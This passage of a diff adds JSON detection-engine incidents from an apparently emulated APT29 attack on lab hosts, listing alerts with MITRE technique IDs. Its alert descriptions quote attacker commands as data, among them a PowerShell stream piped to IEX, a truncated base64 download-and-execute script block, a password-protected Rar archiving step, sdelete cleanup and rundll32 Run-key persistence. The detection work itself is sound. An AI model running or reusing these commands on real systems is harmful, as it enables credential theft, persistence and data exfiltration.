+            "otrf/compound/apt29_evals_day1_manual/apt29_evals_day1_manual_2020-05-01225525.json#185832",
+            "otrf/compound/apt29_evals_day1_manual/apt29_evals_day1_manual_2020-05-01225525.json#169283"
+          ]
+        }
+      ]
+    },
+    {
+      "incident_id": "22dfaee5950fd370",
+      "host": "NASHUA.dmevals.local",
+      "users": [
+        "DMEVALS\\NASHUA$",
+        "DMEVALS\\pbeesly"
+      ],
+      "start": "2020-05-02T03:09:29.430000Z",
+      "end": "2020-05-02T03:16:52Z",
+      "severity": "high",
+      "score": 0.095190694,
+      "techniques": [
+        "T1003.001",
+        "T1021.002",
+        "T1105",
+        "T1204.002",
+        "T1543.003",
+        "T1569.002",
+        "T1574.001"
+      ],
+      "tactics": [
+        "execution",
+        "persistence",
+        "privilege-escalation",
+        "defense-evasion",
+        "credential-access",
+        "lateral-movement",
+        "command-and-control"
+      ],
+      "timeline": [
+        {
+          "time": "2020-05-02T03:09:29.430000Z",
+          "alert_id": "1a51b5a61bb31955",
+          "title": "LSASS Process Memory Access",
+          "severity": "high",
+          "techniques": [
+            "T1003.001"
+          ],
+          "tactics": [
+            "credential-access"
+          ],
+          "score": 0.095190694,
+          "user": null,
+          "description": "event 10; program: C:\\windows\\system32\\wsmprovhost.exe; target process: C:\\windows\\system32\\lsass.exe",
+          "evidence": [
+            "otrf/compound/apt29_evals_day1_manual/apt29_evals_day1_manual_2020-05-01225525.json#91181"
+          ]
+        },
+        {
+          "time": "2020-05-02T03:10:23Z",
+          "alert_id": "58906b34d904e5fa",
+          "title": "Program Written to an Administrative Share",
+          "severity": "medium",
+          "techniques": [
+            "T1021.002"
+          ],
+          "tactics": [
+            "lateral-movement"
+          ],
+          "score": 0.067632912,
+          "user": "DMEVALS\\pbeesly",
+          "description": "event 5145; source address: 10.0.1.4",
+          "evidence": [
+            "otrf/compound/apt29_evals_day1_manual/apt29_evals_day1_manual_2020-05-01225525.json#92341",
+            "otrf/compound/apt29_evals_day1_manual/apt29_evals_day1_manual_2020-05-01225525.json#92344",
+            "otrf/compound/apt29_evals_day1_manual/apt29_evals_day1_manual_2020-05-01225525.json#93862",
+            "otrf/compound/apt29_evals_day1_manual/apt29_evals_day1_manual_2020-05-01225525.json#93863",
+            "otrf/compound/apt29_evals_day1_manual/apt29_evals_day1_manual_2020-05-01225525.json#95062",
+            "otrf/compound/apt29_evals_day1_manual/apt29_evals_day1_manual_2020-05-01225525.json#95063",
+            "otrf/compound/apt29_evals_day1_manual/apt29_evals_day1_manual_2020-05-01225525.json#96011",
+            "otrf/compound/apt29_evals_day1_manual/apt29_evals_day1_manual_2020-05-01225525.json#96013",
+            "otrf/compound/apt29_evals_day1_manual/apt29_evals_day1_manual_2020-05-01225525.json#102152",
+            "otrf/compound/apt29_evals_day1_manual/apt29_evals_day1_manual_2020-05-01225525.json#102153"
+          ]
+        },
+        {
+          "time": "2020-05-02T03:10:23.626000Z",
+          "alert_id": "cfd3b3acfeb41036",
+          "title": "Program or Script Written to a User-Writable Folder",
+          "severity": "low",
+          "techniques": [
+            "T1105"
+          ],
+          "tactics": [
+            "command-and-control"
+          ],
+          "score": 0.027732959,
+          "user": null,
+          "description": "event 11; program: System; file: C:\\Windows\\Temp\\python.exe",
+          "evidence": [
+            "otrf/compound/apt29_evals_day1_manual/apt29_evals_day1_manual_2020-05-01225525.json#92491"
+          ]
+        },
+        {
+          "time": "2020-05-02T03:11:39Z",
+          "alert_id": "025d0d50e4ce5a25",
+          "title": "Suspicious Service Installed",
+          "severity": "high",
+          "techniques": [
+            "T1569.002"
+          ],
+          "tactics": [
+            "execution"
+          ],
+          "score": 0.068217768,
+          "user": null,
+          "description": "event 7045; service: PSEXESVC; service program: %SystemRoot%\\PSEXESVC.exe",
+          "evidence": [
+            "otrf/compound/apt29_evals_day1_manual/apt29_evals_day1_manual_2020-05-01225525.json#94192",
+            "otrf/compound/apt29_evals_day1_manual/apt29_evals_day1_manual_2020-05-01225525.json#94195",
+            "otrf/compound/apt29_evals_day1_manual/apt29_evals_day1_manual_2020-05-01225525.json#95442",
+            "otrf/compound/apt29_evals_day1_manual/apt29_evals_day1_manual_2020-05-01225525.json#95444",
+            "otrf/compound/apt29_evals_day1_manual/apt29_evals_day1_manual_2020-05-01225525.json#96407",
+            "otrf/compound/apt29_evals_day1_manual/apt29_evals_day1_manual_2020-05-01225525.json#96411",
+            "otrf/compound/apt29_evals_day1_manual/apt29_evals_day1_manual_2020-05-01225525.json#102561",
+            "otrf/compound/apt29_evals_day1_manual/apt29_evals_day1_manual_2020-05-01225525.json#102563"
+          ]
+        },
+        {
+          "time": "2020-05-02T03:11:39Z",
+          "alert_id": "f9142228b107e9d8",
+          "title": "Service Installed",
+          "severity": "low",
+          "techniques": [
+            "T1543.003"
+          ],
+          "tactics": [
+            "persistence",
+            "privilege-escalation"
+          ],
+          "score": 0.032950305,
+          "user": null,
+          "description": "event 7045; service: PSEXESVC; service program: %SystemRoot%\\PSEXESVC.exe",
+          "evidence": [
+            "otrf/compound/apt29_evals_day1_manual/apt29_evals_day1_manual_2020-05-01225525.json#94192",
+            "otrf/compound/apt29_evals_day1_manual/apt29_evals_day1_manual_2020-05-01225525.json#94195",
+            "otrf/compound/apt29_evals_day1_manual/apt29_evals_day1_manual_2020-05-01225525.json#95442",
+            "otrf/compound/apt29_evals_day1_manual/apt29_evals_day1_manual_2020-05-01225525.json#95444",
+            "otrf/compound/apt29_evals_day1_manual/apt29_evals_day1_manual_2020-05-01225525.json#96407",
+            "otrf/compound/apt29_evals_day1_manual/apt29_evals_day1_manual_2020-05-01225525.json#96411",
+            "otrf/compound/apt29_evals_day1_manual/apt29_evals_day1_manual_2020-05-01225525.json#102561",
+            "otrf/compound/apt29_evals_day1_manual/apt29_evals_day1_manual_2020-05-01225525.json#102563"
+          ]
+        },
+        {
+          "time": "2020-05-02T03:11:40Z",
+          "alert_id": "0d1c039859836c6f",
+          "title": "Program Run From a User-Writable Folder",
+          "severity": "low",
+          "techniques": [
+            "T1204.002"
+          ],
+          "tactics": [
+            "execution"
+          ],
+          "score": 0.029824351,
+          "user": "DMEVALS\\NASHUA$",
+          "description": "event 4688; program: C:\\Windows\\Temp\\python.exe; command: \"C:\\Windows\\Temp\\python.exe\"; parent: C:\\Windows\\PSEXESVC.exe; account: DMEVALS\\pbeesly",
+          "evidence": [
+            "otrf/compound/apt29_evals_day1_manual/apt29_evals_day1_manual_2020-05-01225525.json#94299",
+            "otrf/compound/apt29_evals_day1_manual/apt29_evals_day1_manual_2020-05-01225525.json#94132",
+            "otrf/compound/apt29_evals_day1_manual/apt29_evals_day1_manual_2020-05-01225525.json#95536",
+            "otrf/compound/apt29_evals_day1_manual/apt29_evals_day1_manual_2020-05-01225525.json#95333",
+            "otrf/compound/apt29_evals_day1_manual/apt29_evals_day1_manual_2020-05-01225525.json#96513",
+            "otrf/compound/apt29_evals_day1_manual/apt29_evals_day1_manual_2020-05-01225525.json#96308",
+            "otrf/compound/apt29_evals_day1_manual/apt29_evals_day1_manual_2020-05-01225525.json#102672",
+            "otrf/compound/apt29_evals_day1_manual/apt29_evals_day1_manual_2020-05-01225525.json#102446"
+          ]
+        },
+        {
+          "time": "2020-05-02T03:11:40.284000Z",
+          "alert_id": "76aa23fe3ccb03b3",
+          "title": "Unsigned Library Loaded From a User-Writable Folder",
+          "severity": "low",
+          "techniques": [
+            "T1574.001"
+          ],
+          "tactics": [
+            "persistence",
+            "privilege-escalation",
+            "defense-evasion"
+          ],
+          "score": 0.052416491,
+          "user": null,
+          "description": "event 7; program: C:\\Windows\\Temp\\python.exe; library: C:\\Windows\\Temp\\python.exe",
+          "evidence": [
+            "otrf/compound/apt29_evals_day1_manual/apt29_evals_day1_manual_2020-05-01225525.json#94179",
+            "otrf/compound/apt29_evals_day1_manual/apt29_evals_day1_manual_2020-05-01225525.json#95336",
+            "otrf/compound/apt29_evals_day1_manual/apt29_evals_day1_manual_2020-05-01225525.json#96311",
+            "otrf/compound/apt29_evals_day1_manual/apt29_evals_day1_manual_2020-05-01225525.json#102450",
+            "otrf/compound/apt29_evals_day1_manual/apt29_evals_day1_manual_2020-05-01225525.json#102654",
+            "otrf/compound/apt29_evals_day1_manual/apt29_evals_day1_manual_2020-05-01225525.json#102717",
+            "otrf/compound/apt29_evals_day1_manual/apt29_evals_day1_manual_2020-05-01225525.json#102720",
+            "otrf/compound/apt29_evals_day1_manual/apt29_evals_day1_manual_2020-05-01225525.json#102733",
+            "otrf/compound/apt29_evals_day1_manual/apt29_evals_day1_manual_2020-05-01225525.json#102734",
+            "otrf/compound/apt29_evals_day1_manual/apt29_evals_day1_manual_2020-05-01225525.json#102739",
+            "otrf/compound/apt29_evals_day1_manual/apt29_evals_day1_manual_2020-05-01225525.json#102759",
+            "otrf/compound/apt29_evals_day1_manual/apt29_evals_day1_manual_2020-05-01225525.json#102783"
+          ]
+        },
+        {
+          "time": "2020-05-02T03:15:04Z",
+          "alert_id": "d7daa30b4ffce6da",
+          "title": "Program Run From a User-Writable Folder",
+          "severity": "low",
+          "techniques": [
+            "T1204.002"
+          ],
+          "tactics": [
+            "execution"
+          ],
+          "score": 0.029935403,
+          "user": "DMEVALS\\pbeesly",
+          "description": "event 4688; program: C:\\Windows\\Temp\\python.exe; command: \"C:\\Windows\\Temp\\python.exe\"; parent: C:\\Windows\\Temp\\python.exe",
+          "evidence": [
+            "otrf/compound/apt29_evals_day1_manual/apt29_evals_day1_manual_2020-05-01225525.json#102702",
+            "otrf/compound/apt29_evals_day1_manual/apt29_evals_day1_manual_2020-05-01225525.json#102644"
+          ]
+        },
+        {
+          "time": "2020-05-02T03:15:04.182000Z",
+          "alert_id": "a39599e941d66502",
+          "title": "Program or Script Written to a User-Writable Folder",
+          "severity": "low",
+          "techniques": [
+            "T1105"
+          ],
+          "tactics": [
+            "command-and-control"
+          ],
+          "score": 0.024362772,
+          "user": null,
+          "description": "event 11; program: C:\\Windows\\Temp\\python.exe; file: C:\\Users\\pbeesly\\AppData\\Local\\Temp\\_MEI29522\\msvcm90.dll",
+          "evidence": [
+            "otrf/compound/apt29_evals_day1_manual/apt29_evals_day1_manual_2020-05-01225525.json#102615",
+            "otrf/compound/apt29_evals_day1_manual/apt29_evals_day1_manual_2020-05-01225525.json#102618",
+            "otrf/compound/apt29_evals_day1_manual/apt29_evals_day1_manual_2020-05-01225525.json#102620",
+            "otrf/compound/apt29_evals_day1_manual/apt29_evals_day1_manual_2020-05-01225525.json#102625",
+            "otrf/compound/apt29_evals_day1_manual/apt29_evals_day1_manual_2020-05-01225525.json#102627",
+            "otrf/compound/apt29_evals_day1_manual/apt29_evals_day1_manual_2020-05-01225525.json#103101",
+            "otrf/compound/apt29_evals_day1_manual/apt29_evals_day1_manual_2020-05-01225525.json#103219"
+          ]
+        },
+        {
+          "time": "2020-05-02T03:16:19Z",
+          "alert_id": "6a3b7d51717dbda5",
+          "title": "Program Run From a User-Writable Folder",
+          "severity": "low",
+          "techniques": [
+            "T1204.002"
+          ],
+          "tactics": [
+            "execution"
+          ],
+          "score": 0.028622524,
+          "user": "DMEVALS\\pbeesly",
+          "description": "event 4688; program: C:\\Windows\\Temp\\Rar.exe; command: \"C:\\Windows\\Temp\\Rar.exe\" a -hpfGzq5yKw C:\\Users\\pbeesly\\Desktop\\working.zip C:\\Users\\pbeesly\\AppData\\Roaming\\working.zip; parent: C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe",
+          "evidence": [
+            "otrf/compound/apt29_evals_day1_manual/apt29_evals_day1_manual_2020-05-01225525.json#105648",
+            "otrf/compound/apt29_evals_day1_manual/apt29_evals_day1_manual_2020-05-01225525.json#105507"
+          ]
+        },
+        {
+          "time": "2020-05-02T03:16:52Z",
+          "alert_id": "a7ba0551cdc60611",
+          "title": "Program Run From a User-Writable Folder",
+          "severity": "low",
+          "techniques": [
+            "T1204.002"
+          ],
+          "tactics": [
+            "execution"
+          ],
+          "score": 0.01894834,
+          "user": "DMEVALS\\pbeesly",
+          "description": "event 4688; program: C:\\Windows\\Temp\\sdelete64.exe; command: .\\sdelete64.exe /accepteula \"C:\\Windows\\Temp\\Rar.exe\"; parent: C:\\Windows\\System32\\cmd.exe",
+          "evidence": [
+            "otrf/compound/apt29_evals_day1_manual/apt29_evals_day1_manual_2020-05-01225525.json#114853",
+            "otrf/compound/apt29_evals_day1_manual/apt29_evals_day1_manual_2020-05-01225525.json#114683",
+            "otrf/compound/apt29_evals_day1_manual/apt29_evals_day1_manual_2020-05-01225525.json#116792",
+            "otrf/compound/apt29_evals_day1_manual/apt29_evals_day1_manual_2020-05-01225525.json#116739",
+            "otrf/compound/apt29_evals_day1_manual/apt29_evals_day1_manual_2020-05-01225525.json#117713",
+            "otrf/compound/apt29_evals_day1_manual/apt29_evals_day1_manual_2020-05-01225525.json#117661"
+          ]
+        }
+      ]
+    }
+  ],
+  "otrf:apt29-day2": [
+    {
+      "incident_id": "8afcd8b42c02058d",
+      "host": "SCRANTON.dmevals.local",
+      "users": [
+        "DMEVALS\\kmalone"
+      ],
+      "start": "2020-05-02T07:51:14.015000Z",
+      "end": "2020-05-02T08:18:37Z",
+      "severity": "low",
+      "score": 0.33044889,
+      "techniques": [
+        "T1105",
+        "T1136.001"
+      ],
+      "tactics": [
+        "persistence",
+        "command-and-control"
+      ],
+      "timeline": [
+        {
+          "time": "2020-05-02T07:51:14.015000Z",
+          "alert_id": "266707b654e892b0",
+          "title": "Program or Script Written to a User-Writable Folder",
+          "severity": "low",
+          "techniques": [
+            "T1105"
+          ],
+          "tactics": [
+            "command-and-control"
+          ],
+          "score": 0.097585103,
+          "user": null,
+          "description": "event 11; program: C:\\windows\\system32\\svchost.exe; file: C:\\Users\\mscott\\AppData\\Local\\Microsoft\\WindowsApps\\python3.7.exe",
+          "evidence": [
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#75755",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#75759",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#75776",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#75779",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#75794",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#75796"
+          ]
+        },
+        {
+          "time": "2020-05-02T08:18:37Z",
+          "alert_id": "f8bf2b33a630fca9",
+          "title": "User Account Created",
+          "severity": "low",
+          "techniques": [
+            "T1136.001"
+          ],
+          "tactics": [
+            "persistence"
+          ],
+          "score": 0.33044889,
+          "user": "DMEVALS\\kmalone",
+          "description": "event 4720; account: SCRANTON\\toby",
+          "evidence": [
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#528785"
+          ]
+        }
+      ]
+    },
+    {
+      "incident_id": "0cdfa0008cbf584d",
+      "host": "NEWYORK.dmevals.local",
+      "users": [],
+      "start": "2020-05-02T08:04:25.741000Z",
+      "end": "2020-05-02T08:04:25.741000Z",
+      "severity": "high",
+      "score": 0.325599569,
+      "techniques": [
+        "T1003.001",
+        "T1055"
+      ],
+      "tactics": [
+        "privilege-escalation",
+        "defense-evasion",
+        "credential-access"
+      ],
+      "timeline": [
+        {
+          "time": "2020-05-02T08:04:25.741000Z",
+          "alert_id": "8ad78e1c2653232c",
+          "title": "LSASS Process Memory Access",
+          "severity": "high",
+          "techniques": [
+            "T1003.001"
+          ],
+          "tactics": [
+            "credential-access"
+          ],
+          "score": 0.325599569,
+          "user": null,
+          "description": "event 10; program: C:\\Windows\\System32\\m.exe; target process: C:\\windows\\system32\\lsass.exe",
+          "evidence": [
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#266251"
+          ]
+        },
+        {
+          "time": "2020-05-02T08:04:25.741000Z",
+          "alert_id": "8fd8db8c94064d44",
+          "title": "Remote Thread Created",
+          "severity": "low",
+          "techniques": [
+            "T1055"
+          ],
+          "tactics": [
+            "defense-evasion",
+            "privilege-escalation"
+          ],
+          "score": 0.229244228,
+          "user": null,
+          "description": "event 8; program: C:\\Windows\\System32\\m.exe; target process: C:\\Windows\\System32\\lsass.exe",
+          "evidence": [
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#266258"
+          ]
+        }
+      ]
+    },
+    {
+      "incident_id": "ab4788e0dcc41839",
+      "host": "UTICA.dmevals.local",
+      "users": [
+        "DMEVALS\\UTICA$",
+        "DMEVALS\\dschrute",
+        "NT AUTHORITY\\LOCAL SERVICE"
+      ],
+      "start": "2020-05-02T07:52:13.019000Z",
+      "end": "2020-05-02T08:15:41.560000Z",
+      "severity": "high",
+      "score": 0.141563783,
+      "techniques": [
+        "T1003.001",
+        "T1047",
+        "T1053.005",
+        "T1055",
+        "T1059.001",
+        "T1105",
+        "T1204.002",
+        "T1218.011",
+        "T1543.003",
+        "T1546.015",
+        "T1547.001",
+        "T1562.001",
+        "T1574.001"
+      ],
+      "tactics": [
+        "execution",
+        "persistence",
+        "privilege-escalation",
+        "defense-evasion",
+        "credential-access",
+        "command-and-control"
+      ],
+      "timeline": [
+        {
+          "time": "2020-05-02T07:52:13.019000Z",
+          "alert_id": "0d7d48d309023ed7",
+          "title": "Program or Script Written to a User-Writable Folder",
+          "severity": "low",
+          "techniques": [
+            "T1105"
+          ],
+          "tactics": [
+            "command-and-control"
+          ],
+          "score": 0.021060411,
+          "user": null,
+          "description": "event 11; program: C:\\windows\\system32\\svchost.exe; file: C:\\Users\\mscott\\AppData\\Local\\Microsoft\\WindowsApps\\python3.7.exe",
+          "evidence": [
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#88655",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#88657",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#88668",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#88669",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#88687",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#88701",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#309677",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#309683",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#309707",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#309712",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#309736",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#309741"
+          ]
+        },
+        {
+          "time": "2020-05-02T07:53:40Z",
+          "alert_id": "e56b8458c9547911",
+          "title": "Program Run From a User-Writable Folder",
+          "severity": "low",
+          "techniques": [
+            "T1204.002"
+          ],
+          "tactics": [
+            "execution"
+          ],
+          "score": 0.023393145,
+          "user": "DMEVALS\\dschrute",
+          "description": "event 4688; program: C:\\Users\\dschrute\\AppData\\Local\\Microsoft\\OneDrive\\19.002.0107.0005\\FileSyncConfig.exe; command: \"C:\\Users\\dschrute\\AppData\\Local\\Microsoft\\OneDrive\\19.002.0107.0005\\FileSyncConfig.exe\"; parent: C:\\Windows\\SysWOW64\\OneDriveSetup.exe",
+          "evidence": [
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#55549",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#97746"
+          ]
+        },
+        {
+          "time": "2020-05-02T07:53:41Z",
+          "alert_id": "ba025f32f0fa3597",
+          "title": "Scheduled Task Registered",
+          "severity": "low",
+          "techniques": [
+            "T1053.005"
+          ],
+          "tactics": [
+            "execution",
+            "persistence",
+            "privilege-escalation"
+          ],
+          "score": 0.049567178,
+          "user": "DMEVALS\\dschrute",
+          "description": "event 4698; task: \\OneDrive Standalone Update Task-S-1-5-21-1719095684-3458891352-3955206944-1108",
+          "evidence": [
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#56394"
+          ]
+        },
+        {
+          "time": "2020-05-02T07:53:41Z",
+          "alert_id": "ee05d1af171ab0da",
+          "title": "Suspicious Scheduled Task Registered",
+          "severity": "medium",
+          "techniques": [
+            "T1053.005"
+          ],
+          "tactics": [
+            "execution",
+            "persistence",
+            "privilege-escalation"
+          ],
+          "score": 0.060879624,
+          "user": "DMEVALS\\dschrute",
+          "description": "event 4698; task: \\OneDrive Standalone Update Task-S-1-5-21-1719095684-3458891352-3955206944-1108",
+          "evidence": [
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#56394"
+          ]
+        },
+        {
+          "time": "2020-05-02T07:53:41.332000Z",
+          "alert_id": "bda99db4d25d0003",
+          "title": "COM Object Registered for One User",
+          "severity": "low",
+          "techniques": [
+            "T1546.015"
+          ],
+          "tactics": [
+            "persistence",
+            "privilege-escalation"
+          ],
+          "score": 0.088852042,
+          "user": null,
+          "description": "event 13; program: C:\\Users\\dschrute\\AppData\\Local\\Microsoft\\OneDrive\\19.002.0107.0005\\FileSyncConfig.exe; registry key: HKU\\S-1-5-21-1719095684-3458891352-3955206944-1108_Classes\\WOW6432Node\\CLSID\\{018D5C66-4533-4307-9B53-224DE2ED1FE6}\\InProcServer32\\(Default); registry value: %%systemroot%%\\SysWow64\\shell32.dll",
+          "evidence": [
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#97874",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#97895"
+          ]
+        },
+        {
+          "time": "2020-05-02T07:53:42Z",
+          "alert_id": "5a23bfa2db56659c",
+          "title": "Program Run From a User-Writable Folder",
+          "severity": "low",
+          "techniques": [
+            "T1204.002"
+          ],
+          "tactics": [
+            "execution"
+          ],
+          "score": 0.026818855,
+          "user": "DMEVALS\\dschrute",
+          "description": "event 4688; program: C:\\Users\\dschrute\\AppData\\Local\\Microsoft\\OneDrive\\OneDrive.exe; command: /setautostart /background; parent: C:\\Windows\\SysWOW64\\OneDriveSetup.exe",
+          "evidence": [
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#57230",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#98461"
+          ]
+        },
+        {
+          "time": "2020-05-02T07:55:06Z",
+          "alert_id": "794363c4d66087c3",
+          "title": "PowerShell Download or Hidden Command Line",
+          "severity": "medium",
+          "techniques": [
+            "T1059.001"
+          ],
+          "tactics": [
+            "execution"
+          ],
+          "score": 0.091743837,
+          "user": "DMEVALS\\dschrute",
+          "description": "event 4688; program: C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe; command: \"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe\" Get-Content '.\\2016_United_States_presidential_election_-_Wikipedia.html' -Stream schemas | IEX; parent: C:\\Windows\\explorer.exe",
+          "evidence": [
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#104572",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#106653"
+          ]
+        },
+        {
+          "time": "2020-05-02T07:55:27Z",
+          "alert_id": "56f86a90349f0ccd",
+          "title": "Suspicious PowerShell Script Block",
+          "severity": "medium",
+          "techniques": [
+            "T1059.001"
+          ],
+          "tactics": [
+            "execution"
+          ],
+          "score": 0.064807438,
+          "user": null,
+          "description": "event 4104; script: [System.Net.ServicePointManager]::ServerCertificateValidationCallback = {$true};$MS=[System.Text.Encoding]::UTF8.GetString([System.Convert]::FromBase64String((new-object system.net.webclient).download...",
+          "evidence": [
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#108212",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#108996",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#109000",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#111317",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#148284",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#148290",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#148292",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#150412",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#374621",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#374622",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#403428",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#403461",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#403472",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#403477",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#403478",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#403495",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#403500",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#403590",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#403591",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#405157",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#496105"
+          ]
+        },
+        {
+          "time": "2020-05-02T07:55:27.379000Z",
+          "alert_id": "480095b601b1a3f2",
+          "title": "Autostart Entry Added to a Run Key",
+          "severity": "medium",
+          "techniques": [
+            "T1547.001"
+          ],
+          "tactics": [
+            "persistence",
+            "privilege-escalation"
+          ],
+          "score": 0.138896031,
+          "user": null,
+          "description": "event 13; program: C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe; registry key: HKU\\S-1-5-21-1719095684-3458891352-3955206944-1108\\Software\\Microsoft\\Windows\\CurrentVersion\\Run\\WebCache; registry value: C:\\windows\\system32\\rundll32.exe C:\\Users\\dschrute\\AppData\\Roaming\\Microsoft\\kxwn.lock,VoidFunc",
+          "evidence": [
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#108351"
+          ]
+        },
+        {
+          "time": "2020-05-02T07:57:13.226000Z",
+          "alert_id": "180dd38d26386e80",
+          "title": "Program or Script Written to a User-Writable Folder",
+          "severity": "low",
+          "techniques": [
+            "T1105"
+          ],
+          "tactics": [
+            "command-and-control"
+          ],
+          "score": 0.020500145,
+          "user": null,
+          "description": "event 11; program: C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe; file: C:\\Users\\dschrute\\AppData\\Local\\Temp\\3jwomafa.dll",
+          "evidence": [
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#135701",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#138039",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#138493",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#143898"
+          ]
+        },
+        {
+          "time": "2020-05-02T07:57:13.788000Z",
+          "alert_id": "fe2d0cef6d96dab9",
+          "title": "Program or Script Written to a User-Writable Folder",
+          "severity": "low",
+          "techniques": [
+            "T1105"
+          ],
+          "tactics": [
+            "command-and-control"
+          ],
+          "score": 0.017314556,
+          "user": null,
+          "description": "event 11; program: C:\\Windows\\Microsoft.NET\\Framework64\\v4.0.30319\\csc.exe; file: C:\\Users\\dschrute\\AppData\\Local\\Temp\\3jwomafa.dll",
+          "evidence": [
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#135916",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#138266",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#138732",
+            "otrf/compound/apt29_evals_day2_manual/apt29_evals_day2_manual_2020-05-02035409.json#144103"
+          ]
+        },
+        {
+          "time": "2020-05-02T07:58:06Z",
+          "alert_id": "a7b2e7c6b54785cf",
+          "title": "Encoded PowerShell Command Line",
+          "severity": "medium",
+          "techniques": [
+            "T1059.001"
+          ],
+          "tactics": [
+            "execution"
+          ],
+          "score": 0.131018833,
+          "user": "DMEVALS\\dschrute",
